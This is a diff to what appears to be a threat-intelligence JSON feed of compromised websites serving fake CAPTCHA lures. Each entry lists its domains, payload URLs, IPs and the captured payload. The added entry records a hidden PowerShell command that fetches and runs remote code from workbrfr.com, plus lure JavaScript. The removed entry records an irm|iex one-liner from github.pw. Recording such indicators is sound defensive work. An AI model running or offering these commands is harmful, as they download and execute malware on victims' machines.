@@ -1,5 +1,38 @@
 [
   {
+    "UrlDomain": "avisosacrilico.abellopublicidad.com",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "cm.classlist.remove",
+      "modal.classlist.remove",
+      "sp.style.display",
+      "ck.style.display",
+      "dh2.style.overflow",
+      "dh2.style.overscrollbehavior",
+      "db2.style.overflow",
+      "db2.style.overscrollbehavior"
+    ],
+    "PayloadUrl": [
+      "https://workbrfr.com/952c6be8558021d9",
+      "https://workbrfr.com/d157e6a6d65ae2a6"
+    ],
+    "IP": [
+      "31.170.166.223"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29934737",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/952c6be8558021d9 -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
+    "ResolvedDownloadUrl": [
+      "https://workbrfr.com/952c6be8558021d9"
+    ],
+    "ReportId": "cmx3ybq5c0c6p0oml8qpq57n0",
+    "ScannedAt": "2026-12-01T00:21:19.585000+00:00"
+  },
+  {
     "UrlDomain": "gazetascanner.com",
     "DeliveryUrl": [
       "workbrfr.com",
@@ -17240,24 +17273,5 @@
     ],
     "ReportId": "cmwk0b89t19c30oml69o3fcb7",
     "ScannedAt": "2026-11-17T01:21:32.121000+00:00"
-  },
-  {
-    "UrlDomain": "www.gsrunners.it",
-    "DeliveryUrl": [
-      "github.pw"
-    ],
-    "PayloadUrl": [
-      "https://github.pw/8pchkbdes5/167d3c85ee383e0e"
-    ],
-    "IP": [
-      "31.11.36.33"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://github[.]pw/8pchkbdes5/167d3c85ee383e0e')|iex",
-    "ResolvedDownloadUrl": [
-      "https://github.pw/8pchkbdes5/167d3c85ee383e0e"
-    ],
-    "ReportId": "cmwjyukd3198l0omlbovyvnwg",
-    "ScannedAt": "2026-11-17T00:40:35.020000+00:00"
   }
 ]
